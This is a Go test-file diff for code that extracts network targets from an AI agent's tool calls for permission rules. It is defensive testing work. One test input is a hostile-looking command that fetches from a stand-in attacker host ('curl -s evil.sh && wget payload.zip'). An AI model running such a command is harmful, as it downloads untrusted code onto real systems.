@@ -44,6 +44,11 @@ func TestExtractToolTargets(t *testing.T) {
 		{"mcp field without scheme", "mcp__x__probe", `{"options":{"host":"db.corp"},"note":"ignore evil.example.com"}`,
 			[]string{"db.corp"}, true},
 		{"tool without target fields", "mcp__x__list", `{"limit":5}`, []string{}, false},
+		{"file names that are also tlds are files", "Bash", `{"command":"terraform validate main.tf && g++ a.cc && perl x.pl && cat README.md"}`, []string{}, false},
+		{"a tld-like name next to a network program is a host", "Bash", `{"command":"curl -s evil.sh && wget payload.zip"}`,
+			[]string{"evil.sh", "payload.zip"}, true},
+		{"monitor command", "Monitor", `{"command":"tail -f access.log | grep 10.0.0.9"}`, []string{"10.0.0.9"}, false},
+		{"monitor url source", "Monitor", `{"url":"wss://feed.lab.internal/events"}`, []string{"wss://feed.lab.internal/events"}, true},
 	}
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
@@ -111,5 +116,16 @@ func TestToolCheckMessagesAreTranslated(t *testing.T) {
 		if err := locale.ValidateTranslations([]string{key}); err != nil {
 			t.Fatal(err)
 		}
+	}
+}
+
+func TestRuleInputDropsShellDescriptionOnly(t *testing.T) {
+	got := string(ruleInput("Bash", json.RawMessage(`{"command":"make","description":"halt on first error"}`)))
+	if strings.Contains(got, "halt") || !strings.Contains(got, `"command":"make"`) {
+		t.Fatalf("shell description must not reach rules: %s", got)
+	}
+	web := `{"url":"https://a.lab/","prompt":"x","description":"keep"}`
+	if got := string(ruleInput("WebFetch", json.RawMessage(web))); got != web {
+		t.Fatalf("other tools are matched unchanged: %s", got)
 	}
 }
